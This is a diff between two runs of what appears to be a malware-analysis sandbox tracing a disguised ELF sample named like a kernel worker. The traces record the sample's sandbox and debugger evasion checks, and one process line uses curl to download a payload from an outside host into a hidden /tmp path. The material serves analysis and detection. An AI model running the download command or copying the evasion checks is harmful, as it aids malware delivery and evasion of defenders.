@@ -1,4 +1,4 @@
-V102GB INT 1141591 T Sat Jan  2 02:08:33 2027
+V102GB INT 1141591 T Sat Jan  2 02:09:15 2027
 DL 
 SAMPLE 7804781 f851e5103689671e2f8d86f368bacf22bfa662279d08f61ea1303eb4e1bb503d OK True
 ELF type 3 entry 0x1d5f
@@ -14,120 +14,31 @@ PS 5     2 kworker/0:0H    [kworker/0:0H]
 21893     2 kworker/1:0     [kworker/1:0]
 22395     2 kworker/u4:1    [kworker/u4:1]
 25108     2 kworker/0:0     [kworker/0:0]
-25494     2 kworker/1:1     [kworker/1:1]
-28982     2 kworker/0:3     [kworker/0:3]
-30364     2 kworker/u4:0    [kworker/u4:0]
-STOP1 4991 WSTOP True SIG 19 PID 23426
+25332 25326 sh              /bin/sh -c curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e; echo RC=$?
+25333 25332 curl            curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2b
+STOP1 4991 WSTOP True SIG 19 PID 26176
 SETOPT 0 ERRNO 0
 PSYC 0 ERRNO 0
-EXIT pid 23426 code 0 t 0.179
-EXIT pid 23450 code 0 t 0.188
-EXIT pid 23479 code 0 t 0.34
-GATE_STEP_ON pid=23451 rip=0x7fbe3539af1bL t=0.343
-EXIT pid 23451 code 0 t 0.457
-ECHILD t 0.457 alive False
-GATEEND gforced=0 gmode=1 gacc=0 gsaw=1 gst=0 gbase=0x7fbe35397000
-TOTAL 70
-PIDS [23426, 23450, 23451, 23479]
-SPOOFN 3
-SP SPOOF pid=23451 nr=open path=/proc/self/status -> /tmp/.k9r-st-1141591 rsp=140727229443632
-SP STATUSRD pid=23451 fd=3 n=1211 snip='TracerPid:\t0\nUid:\t0\t0\t0\t0\n'
-SP PTRACE_SPOOF pid=23479 req=0 pidarg=0
-S 23426 0.041 open(/tmp/.tmp/.cache-c2t-1141591/out.log) = 3
-S 23426 0.056 dup2(old=3 new=1) = 1
-S 23426 0.071 dup2(old=3 new=2) = 2
-S 23426 0.078 close() = 0
-S 23426 0.083 execve(/tmp/.kworker-u8-ac0e) = 0
-S 23426 0.091 open(/proc/self/environ) = 3
-S 23426 0.095 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
-S 23426 0.101 read(fd=3 /proc/self/environ n=4095) = 0
-S 23426 0.107 close() = 0
-S 23426 0.122 open(/proc/self/environ) = 3
-S 23426 0.128 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
-S 23426 0.133 read(fd=3 /proc/self/environ n=4095) = 0
-S 23426 0.138 close() = 0
-S 23426 0.143 getppid() = 23017
-S 23426 0.148 open(/proc/self/environ) = 3
-S 23426 0.153 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
-S 23426 0.16 read(fd=3 /proc/self/environ n=4095) = 0
-S 23426 0.166 close() = 0
-S 23426 0.173 fork() = 23450
-S 23450 0.176 setsid() = 23450
-S 23450 0.184 fork() = 23451
-S 23451 0.186 open(/dev/null) = 3
-S 23451 0.191 dup2(old=3 new=0) = 0
-S 23451 0.197 dup2(old=3 new=1) = 1
-S 23451 0.203 dup2(old=3 new=2) = 2
-S 23451 0.209 close() = 0
-S 23451 0.214 readlinkat(/proc/self/exe) = 21
-S 23451 0.219 open(/proc/self/environ) = 3
-S 23451 0.225 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
-S 23451 0.23 read(fd=3 /proc/self/environ n=4095) = 0
-S 23451 0.235 close() = 0
-S 23451 0.24 open(/proc/self/status) = 3
-S 23451 0.246 read(fd=3 /proc/self/status n=4095) = 1211 data='Name:\t.kworker-u8-ac0\nUmask:\t0022\nState:\tR (running)\nTgid:\t23451\nNgid:\t0\nPid:\t23451\nPPid:\t1\nTracerPid:\t0\nUid:\t0\t0\t0\t0\nGid:\t0\t0\t0\t0\nFDSize:\t64\nGroups:\t0 \nVmPeak:\t     
-S 23451 0.252 close() = 0
-S 23451 0.257 access(/sandbox) = -2 ret=-2
-S 23451 0.263 access(/cuckoo) = -2 ret=-2
-S 23451 0.268 access(/home/cuckoo) = -2 ret=-2
-S 23451 0.273 access(/tmp/cuckoo) = -2 ret=-2
-S 23451 0.294 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
-S 23451 0.311 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
-S 23451 0.333 fork() = 23479
-S 23451 0.352 access(/opt/sandbox) = -2 ret=-2
-S 23451 0.358 access(/home/sandbox) = -2 ret=-2
-S 23451 0.364 access(/tmp/sandbox) = -2 ret=-2
-S 23451 0.37 open(/proc/meminfo) = 3
-S 23451 0.375 read(fd=3 /proc/meminfo n=1023) = 1023 data='MemTotal:        3880392 kB\nMemFree:         2232820 kB\nMemAvailable:    2678612 kB\nBuffers:               0 kB\nCached:           805648 kB\nSwapCached:            0 kB\nActive:          1119968 kB
-S 23451 0.381 close() = 0
-S 23451 0.386 open(/proc) = 3
-S 23451 0.425 close() = 0
-S 23451 0.436 socket(dom=1 type=524289) = 3
-S 23451 0.446 bind(fd=3) = -98
-S 23451 0.451 close() = 0
-SHOWN 52 OF 52
+EXIT pid 26176 code 127 t 0.087
+ECHILD t 0.087 alive False
+GATEEND gforced=0 gmode=0 gacc=0 gsaw=0 gst=0 gbase=0x0
+TOTAL 6
+PIDS [26176]
+SPOOFN 0
+S 26176 0.02 open(/tmp/.tmp/.cache-c2t-1141591/out.log) = 3
+S 26176 0.026 dup2(old=3 new=1) = 1
+S 26176 0.05 dup2(old=3 new=2) = 2
+S 26176 0.055 close() = 0
+S 26176 0.082 execve(/tmp/.kworker-u8-ac0e) = -26
+SHOWN 5 OF 5
 LAST40
-L 23451 open(/proc/self/environ) = 3
-L 23451 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
-L 23451 read(fd=3 /proc/self/environ n=4095) = 0
-L 23451 close() = 0
-L 23451 open(/proc/self/status) = 3
-L 23451 read(fd=3 /proc/self/status n=4095) = 1211 data='Name:\t.kworker-u8-ac0\nUmask:\t0022\nState:\tR (running)\nTgid:\t23451\nNgid:\t0\nPid:\t23451\nPPid:\t1\nTracerPid:\t0\nUid:\t0\t0\t0\t0\nGid:\t0\t0\t0\t0\nFDSize:\t64\nGroups:\t0 \nVmPeak:\t     168 kB
-L 23451 close() = 0
-L 23451 access(/sandbox) = -2 ret=-2
-L 23451 access(/cuckoo) = -2 ret=-2
-L 23451 access(/home/cuckoo) = -2 ret=-2
-L 23451 access(/tmp/cuckoo) = -2 ret=-2
-L 23451 sys228() = 0
-L 23451 sys228() = 0
-L 23451 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
-L 23451 sys228() = 0
-L 23451 sys228() = 0
-L 23451 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
-L 23451 sys228() = 0
-L 23451 sys228() = 0
-L 23451 fork() = 23479
-L 23479 ptrace(req=0 pid=0 addr=0) = 0 SPOOFED
-L 23451 wait4(pid=23479) = 23479
-L 23451 access(/opt/sandbox) = -2 ret=-2
-L 23451 access(/home/sandbox) = -2 ret=-2
-L 23451 access(/tmp/sandbox) = -2 ret=-2
-L 23451 open(/proc/meminfo) = 3
-L 23451 read(fd=3 /proc/meminfo n=1023) = 1023 data='MemTotal:        3880392 kB\nMemFree:         2232820 kB\nMemAvailable:    2678612 kB\nBuffers:               0 kB\nCached:           805648 kB\nSwapCached:            0 kB\nActive:          1119968 kB\nInac
-L 23451 close() = 0
-L 23451 open(/proc) = 3
-L 23451 getdents64() = 2040
-L 23451 getdents64() = 2048
-L 23451 getdents64() = 2048
-L 23451 getdents64() = 2048
-L 23451 getdents64() = 480
-L 23451 getdents64() = 0
-L 23451 close() = 0
-L 23451 sys102() = 0
-L 23451 socket(dom=1 type=524289) = 3
-L 23451 bind(fd=3) = -98
-L 23451 close() = 0
-RC 0 TMO False DUR 0.458
+L 26176 chdir() = 0
+L 26176 open(/tmp/.tmp/.cache-c2t-1141591/out.log) = 3
+L 26176 dup2(old=3 new=1) = 1
+L 26176 dup2(old=3 new=2) = 2
+L 26176 close() = 0
+L 26176 execve(/tmp/.kworker-u8-ac0e) = -26
+RC 127 TMO False DUR 0.088
 OUTLOG ''
 DONE
 ** WARNING: connection is not using a post-quantum key exchange algorithm.
